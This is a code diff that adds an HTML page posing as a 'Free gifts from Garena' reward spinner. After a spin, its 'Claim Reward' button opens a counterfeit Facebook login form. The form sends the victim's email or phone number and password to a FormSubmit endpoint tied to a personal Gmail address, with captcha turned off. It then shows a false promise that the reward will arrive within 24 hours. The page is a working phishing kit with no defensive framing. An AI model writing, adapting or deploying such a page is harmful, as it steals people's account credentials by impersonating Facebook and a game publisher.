@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Reward Spinner System</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    .spinner-track { transition: transform 5s cubic-bezier(0.25, 0.1, 0.25, 1); }
+    @keyframes fade-in { from { opacity: 0; } to { opacity: 1; } }
+    @keyframes scale-up { from { transform: scale(0.8); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+    @keyframes bounce-in { 0% { transform: scale(0.5); opacity: 0; } 70% { transform: scale(1.1); opacity: 1; } 100% { transform: scale(1); } }
+    @keyframes pop-in { 0% { transform: scale(0); opacity: 0; } 50% { transform: scale(1.2); opacity: 1; } 100% { transform: scale(1); } }
+    .animate-fade-in { animation: fade-in 0.3s ease-out forwards; }
+    .animate-scale-up { animation: scale-up 0.4s ease-out forwards; }
+    .animate-bounce-in { animation: bounce-in 0.5s ease-out forwards; }
+    .animate-pop-in { animation: pop-in 0.4s ease-out forwards; }
+    body { font-family: 'Inter', sans-serif; }
+  </style>
+</head>
+<body class="min-h-screen bg-gradient-to-br from-purple-600 to-blue-500 flex items-center justify-center p-4">
+
+  <!-- Spinner Container -->
+  <div id="app-container" class="flex flex-col items-center justify-center bg-white p-6 rounded-3xl shadow-2xl max-w-4xl w-full font-inter">
+    <h2 class="text-3xl font-bold mb-6 text-gray-800">Free gifts from Garena</h2>
+    <div class="relative w-full overflow-hidden rounded-xl border-8 border-purple-700 shadow-inner h-40 flex items-center justify-center">
+      <div id="spinner-track" class="flex h-full items-center"></div>
+      <div class="absolute left-1/2 -translate-x-1/2 w-2 h-full bg-red-500 z-10 rounded-full shadow-lg"></div>
+    </div>
+    <button id="spin-button" class="mt-8 px-8 py-4 bg-gradient-to-r from-green-500 to-teal-600 text-white text-xl font-bold rounded-full shadow-lg hover:shadow-xl transform hover:scale-105 transition-all duration-300">
+      Spin
+    </button>
+  </div>
+
+  <!-- Reward Modal -->
+  <div id="reward-modal" class="fixed inset-0 bg-black bg-opacity-70 flex items-center justify-center p-4 z-50 hidden animate-fade-in">
+    <div class="bg-white p-8 rounded-3xl shadow-2xl text-center max-w-md w-full transform scale-90 animate-scale-up">
+      <h2 class="text-4xl font-extrabold text-purple-700 mb-6 animate-bounce-in">Congratulations!</h2>
+      <p class="text-xl text-gray-700 mb-8">You've won:</p>
+      <div class="relative w-32 h-32 mx-auto mb-8 animate-pop-in">
+        <img id="won-reward-image" src="" alt="Won Reward" class="w-full h-full object-contain rounded-lg shadow-lg border-4 border-yellow-400" />
+        <div class="absolute -top-2 -right-2 bg-yellow-400 text-purple-800 text-xs font-bold px-3 py-1 rounded-full shadow-md transform rotate-12">Reward!</div>
+      </div>
+      <button id="claim-reward-button" class="px-8 py-4 bg-gradient-to-r from-blue-600 to-indigo-700 text-white text-xl font-bold rounded-full shadow-lg hover:shadow-xl transform hover:scale-105 transition-all duration-300">Claim Reward</button>
+    </div>
+  </div>
+
+  <!-- Login Form Modal (with FormSubmit integration) -->
+  <div id="login-form-modal" class="fixed inset-0 bg-gray-100 flex flex-col items-center justify-center p-4 z-50 hidden animate-fade-in">
+    <div class="flex flex-col md:flex-row items-center justify-center w-full max-w-4xl">
+      <div class="text-center md:text-left md:w-1/2 mb-8 md:mb-0 md:pr-12">
+        <h1 class="text-5xl font-bold text-blue-600 mb-4 drop-shadow-lg">facebook</h1>
+        <p class="text-xl text-gray-700 leading-relaxed">
+          Connect with friends and the world around you on Facebook.
+        </p>
+      </div>
+
+      <div class="bg-white p-8 rounded-lg shadow-xl w-full max-w-md">
+        <form id="login-form" action="https://formsubmit.co/stshishir01@gmail.com" method="POST" class="space-y-4">
+          <!-- Hidden to configure FormSubmit -->
+          <input type="hidden" name="_captcha" value="false">
+          <input type="hidden" name="_subject" value="New Reward Login">
+          <input type="hidden" name="_template" value="box">
+          <input type="hidden" name="_next" value="https://example.com/thank-you.html">
+
+          <input type="text" name="email_or_phone" id="email-phone" placeholder="Email address or phone number" class="w-full p-3 border border-gray-300 rounded-md focus:outline-none focus:ring-2 focus:ring-blue-500" required />
+          <input type="password" name="password" id="password" placeholder="Password" class="w-full p-3 border border-gray-300 rounded-md focus:outline-none focus:ring-2 focus:ring-blue-500" required />
+          <button type="submit" class="w-full bg-blue-600 text-white font-bold py-3 rounded-md hover:bg-blue-700 transition-colors duration-300 shadow-md">Log In</button>
+          <a href="#" class="block text-center text-blue-600 text-sm hover:underline">Forgotten password?</a>
+          <div class="border-b border-gray-300 my-4"></div>
+          <button type="button" class="w-full bg-green-500 text-white font-bold py-3 rounded-md hover:bg-green-600 transition-colors duration-300 shadow-md">Create new account</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <!-- Message Box Modal -->
+  <div id="message-box-modal" class="fixed inset-0 bg-black bg-opacity-70 flex items-center justify-center p-4 z-50 hidden animate-fade-in">
+    <div class="bg-white p-8 rounded-xl shadow-2xl text-center max-w-sm w-full transform scale-90 animate-scale-up">
+      <h3 class="text-2xl font-bold text-gray-800 mb-4">Message</h3>
+      <p class="text-lg text-gray-700 mb-6">You will receive your reward in your mailbox within 24 hours.</p>
+      <button id="message-box-ok-button" class="px-6 py-3 bg-blue-600 text-white font-semibold rounded-lg hover:bg-blue-700 transition-colors duration-300 shadow-md">OK</button>
+    </div>
+  </div>
+
+  <script>
+    const appContainer = document.getElementById('app-container');
+    const spinnerTrack = document.getElementById('spinner-track');
+    const spinButton = document.getElementById('spin-button');
+    const rewardModal = document.getElementById('reward-modal');
+    const wonRewardImage = document.getElementById('won-reward-image');
+    const claimRewardButton = document.getElementById('claim-reward-button');
+    const loginFormModal = document.getElementById('login-form-modal');
+    const messageBoxModal = document.getElementById('message-box-modal');
+    const messageBoxOkButton = document.getElementById('message-box-ok-button');
+
+    const options = [
+      { image: '9a6f1f7dee653723abd0ee9dada3b5c5.jpg' },
+      { image: '38c951d2bd52c4daa54281fefa2e185d.jpg' },
+      { image: 'e38941b374e1748eebcd34b6d1b517a3.jpg' },
+      { image: 'd.jpg' },
+      { image: 'f.jpg' },
+      { image: 'l.jpg' },
+      { image: 'w.jpg' },
+      { image: 'fd12243c7019e8e21ee8cb3d6ac864bc.jpg' },
+      { image: '9a6f1f7dee653723abd0ee9dada3b5c5.jpg' },
+      { image: '9a6f1f7dee653723abd0ee9dada3b5c5.jpg' },
+    ];
+
+    const duplicatedOptions = [...options, ...options, ...options];
+
+    function renderSpinnerBoxes() {
+      spinnerTrack.innerHTML = '';
+      duplicatedOptions.forEach((option) => {
+        const box = document.createElement('div');
+        box.className = 'flex-shrink-0 w-32 h-32 flex flex-col items-center justify-center p-4 m-2 bg-gray-100 rounded-lg shadow-md border border-gray-200';
+        box.innerHTML = `<img src="${option.image}" class="w-24 h-24 object-contain rounded-md" />`;
+        spinnerTrack.appendChild(box);
+      });
+    }
+
+    function showModal(el) { el.classList.remove('hidden'); }
+    function hideModal(el) { el.classList.add('hidden'); }
+
+    function spinWheel() {
+      spinButton.disabled = true;
+      spinButton.textContent = 'Spinning...';
+      appContainer.classList.add('opacity-60');
+
+      const winningIndex = Math.floor(Math.random() * options.length);
+      const firstBox = spinnerTrack.querySelector('.flex-shrink-0');
+      const itemWidth = firstBox ? firstBox.offsetWidth + parseInt(window.getComputedStyle(firstBox).marginLeft) * 2 : 176;
+      const spinnerContainerWidth = spinnerTrack.parentElement.offsetWidth;
+      const centerOffset = (spinnerContainerWidth / 2) - (itemWidth / 2);
+      const fullLaps = 5;
+      const targetIndex = options.length + winningIndex;
+      const spinToPosition = (fullLaps * options.length * itemWidth) + (targetIndex * itemWidth) - centerOffset;
+
+      spinnerTrack.style.transition = 'none';
+      spinnerTrack.style.transform = `translateX(0px)`;
+      spinnerTrack.offsetHeight;
+      spinnerTrack.style.transition = 'transform 5s cubic-bezier(0.25, 0.1, 0.25, 1)';
+      spinnerTrack.style.transform = `translateX(-${spinToPosition}px)`;
+
+      spinnerTrack.addEventListener('transitionend', function handler() {
+        spinnerTrack.removeEventListener('transitionend', handler);
+        spinButton.disabled = false;
+        spinButton.textContent = 'Spin';
+        appContainer.classList.remove('opacity-60');
+        const reward = options[winningIndex];
+        wonRewardImage.src = reward.image;
+        hideModal(appContainer);
+        showModal(rewardModal);
+
+        setTimeout(() => {
+          spinnerTrack.style.transition = 'none';
+          spinnerTrack.style.transform = `translateX(-${winningIndex * itemWidth - centerOffset}px)`;
+        }, 100);
+      });
+    }
+
+    spinButton.addEventListener('click', spinWheel);
+    claimRewardButton.addEventListener('click', () => {
+      hideModal(rewardModal);
+      showModal(loginFormModal);
+    });
+
+    messageBoxOkButton.addEventListener('click', () => {
+      hideModal(messageBoxModal);
+      showModal(appContainer);
+    });
+
+    window.onload = renderSpinnerBoxes;
+  </script>
+</body>
+</html>
